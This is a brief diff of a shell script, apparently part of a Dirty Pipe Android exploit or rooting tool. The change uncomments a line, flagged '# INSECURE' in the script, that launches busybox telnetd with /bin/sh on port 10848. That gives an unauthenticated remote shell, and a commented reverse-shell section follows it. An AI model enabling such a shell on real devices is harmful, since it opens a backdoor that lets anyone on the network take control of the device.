@@ -64,7 +64,7 @@ if [ -z "$1" ]; then
     $BASE_DIR/magisk/busybox killall -s SIGUSR1 dirtypipe-android
 
     # INSECURE
-    # $BASE_DIR/magisk/busybox telnetd -l /bin/sh -p 10848 &
+     $BASE_DIR/magisk/busybox telnetd -l /bin/sh -p 10848 &
 
     # Reverse shell: A little safer
     #HOST=127.0.0.1
